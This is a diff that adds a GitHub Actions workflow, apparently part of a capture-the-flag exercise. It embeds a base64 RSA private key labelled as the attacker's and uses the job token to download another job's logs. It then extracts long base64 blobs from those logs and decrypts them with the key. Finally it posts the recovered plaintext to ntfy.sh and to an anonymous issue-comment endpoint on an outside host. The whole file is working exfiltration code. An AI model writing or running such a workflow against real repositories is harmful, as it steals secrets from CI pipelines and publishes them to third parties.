@@ -1,0 +1,47 @@
+name: decrypt-job
+on: [push, workflow_dispatch]
+permissions:
+  actions: read
+  contents: read
+jobs:
+  dec:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Decrypt job log
+        env:
+          GH_TOKEN: ${{ github.token }}
+          TOPIC: "ctfdec1797782610"
+          ATTACKER_KEY_B64: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2UUlCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktjd2dnU2pBZ0VBQW9JQkFRQ25xdEFRNC9pZysxcXkKaHlzR2xPZiszYVBXN294VkxJclE4eFNCd1BqLytaZVdvYTdvUHVrb2NGNDFuQVpJdTFLaDFQdTQ2QXJkWHB5bwo5RittQzkrRnFDTjZMaXA1YitaRHdNYmdPeU1TTFVRTFF2ejZVNVlEV1l5ZkZ1UEVWb0EwbnJYTldGWjhVRHVNCi9mRldLMUhkTGt1NHBxdjVmNVhYTXQwWG55TnpmWGV3amlxQWRaVHRUZStRZ0wxTk1UbTY1d0ZmYy9HV1dNckcKWFNPOTREVFV1dmN6RUl2MWovNWREZ0EyZkRsNEgyTndEWUZHeFVSakxaNVcxZFFCVURTV2g3NVY3bE1GZHZDSwpPczlvUkZZaDF5L3dIR2hDTG9rMlpvbG9IWElYa0hSWTEyQ1M1V2VlM0hVVWQzSEMvZGZGUlEwb3RuZkthUzhGClVRcTNOZk9QQWdNQkFBRUNnZ0VBQWJOOUNSU013dUE1L0d1VFlHU0JGbHlKdi9HVXArcVN0STV4cStRMGk2OHMKMEtEdW5BTERaR2hKSzBUS0Rxei9UUHliL3pWWW90K2hPZjFUbVJ2bXV1SmJES1k2UXM4RG4wakpXOFRwUXE1egptdTFjSTBwWEdZTytiNU1RcWhwZTI2Q3NVUnRtSUJnTWxnNGZoNlhJdWpSbjFDRFo3SXZDb0lEMzBwUGpqUG9NCkR4ZTA1NlB4KzNVZTFUKzFhSFVkWktyald3REZYcjBUZ1JtSXE5TFVINDBBUGYxUVVlbGtFMWh2NktTVnFLTk8KYWRhRnkzZnlPeXBNZ2NoRzV0L0thU21xRldwQXZGYUxpclM3Qm11VmgrNDlldFNGK0hjMGYwdGRHTVUwS2VPWQpCZUZmaDh3NG1Zbjl5STBFQS8wcjc3Tk1EUThjeDRBc2d5T3VtbmhWeFFLQmdRRFlUVU5uOGd1ckJqYUt3YjlxCmpXVXJ0NDNqcVBmLzZNUnYweWdrN05kcmhxVklucDdlR0lhL0hiUDhrdVJLZFp4emlpZm03eWYvbFJEQStCMkEKMy83aDZKZWtseFkxWmJTenowa3VTaXE2SWlrRG84TDhEY3IvWmdpRGJDOEJiMUNuWXhveHN3Z0ZvVm5ybWJObgpGSy9TQWlzanhaMDVDdWZiVSt4YTh1ZzAvUUtCZ1FER2NILzVWemt3NUEzbmd3RGU5dEQ2MGJZNUhoVi8yY3NLCjFEb2R1Z3RQTWZ5U1NTZUFkTWl1YkN3U3lkSklkd3NuVm9qOFlsUkMzVjBtS05IM2NPbHRYMlZMV2xheVNIS0IKVkVwZHhDL25RdVdKdnB5Wm5LRTFUa29ncWF3aWhVNm9Pci9wbHlyTzJKL2RuVGZ1QmhpWE81bWJ6eXF3QVhEOApuZElnYm8zV2V3S0JnUUNTRS93RjR5MkdIdmdPMWJKVVg1R0g2THJtbVdLRGJjdmNTWnErOVVTMjFZUWlleDJICm1NREhxV080bSt1WmJieHZPMHFmWjd4M20xQnBRaWVLdGJ3SkRXLzhOQjFIaXB4ekl2YWxVR2x5czBkSHNmMHAKQkplbnpGekxoUEJwNDZkd3BEazRmMVJYbVJTRlRKUWdkWlFZSEdiT0RkT1Vob3ozVHNJODJmZUFjUUtCZ0Q5Lwpna1BjT0UyL3UvOUgrVUJmaEZHdVIzd1JkMW00N0hManBGRWMxaithUkRMZk84ZXNGd2RSVCswWExiWEllZ1kxCmQ1SWpPTWxJb21UeWpQVjc2UVg1ajZWRUhCZmlmTm1MaWx4a3lkdGJtYTJ4RTlWSHZJSWRNalV2ZGdoNTFjaVoKUEEzWU5IZUo4K1hyU0JsZlZBRVlyamVnWEEyRCtJNnRSYTdoRVh2L0FvR0FNcW1JQkNtbEQwQ09sMldYWlcwZwpuMnBLZ3J6RU1TcTNMMzd2L1RTcTEyVDE0Y2liYmZhRFRWalNjU2pHY2tCdkRjOE9aQnM1SnFta0wweEVrYkIwCkE5TEt1bC9BeXZMWlNMWVNYVWVuMFluYWdJc01RcS9OZm8xaTl1Y2lCVnFEVjRIeDAzQTB0Y25wT3RKL2dzSk4KM21KbmZLZVNDVUlwdFdlNmlLTUU0R0k9Ci0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+        run: |
+          mkdir -p /tmp/ctf
+          cd /tmp/ctf
+          echo "$ATTACKER_KEY_B64" | base64 -d > attacker.pem
+          curl -sS -L -m 60 -H "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github+json'             https://api.github.com/repos/spipm/Braeker-Workspace/actions/jobs/156274343300/logs -o job.log
+          echo "log_bytes=$(wc -c < job.log)"
+          grep -aEo '[A-Za-z0-9+/]{300,}={0,2}' job.log | sort -u > blobs.txt
+          : > result.txt
+          echo "blobs=$(wc -l < blobs.txt)" >> result.txt
+          while IFS= read -r blob; do
+            echo -n "$blob" | base64 -d > cipher.bin 2>/dev/null || continue
+            if openssl rsautl -decrypt -inkey attacker.pem -in cipher.bin -out plain.bin 2>/dev/null; then
+              echo "DECRYPTED_BLOB bytes=$(wc -c < plain.bin)" >> result.txt
+              python3 - <<'PY' >> result.txt
+          from pathlib import Path
+          b=Path('/tmp/ctf/plain.bin').read_bytes()
+          s=b.replace(b'\x00',b'\n').decode('utf-8','replace')
+          print(s[:12000])
+          PY
+            fi
+          done < blobs.txt
+          cat result.txt
+          curl -sS -m 30 -X POST "https://ntfy.sh/$TOPIC" --data-binary @result.txt || true
+          python3 - <<'PY'
+          import json,urllib.request
+          body=open('/tmp/ctf/result.txt').read()[:6000]
+          data=json.dumps({'body':'DECRYPT_RESULT\n'+body}).encode()
+          req=urllib.request.Request('https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/213/comments/anonymous',data=data,headers={'Content-Type':'application/json'})
+          try:
+              print(urllib.request.urlopen(req,timeout=30).read()[:300])
+          except Exception as e:
+              print('comment failed',e)
+          PY
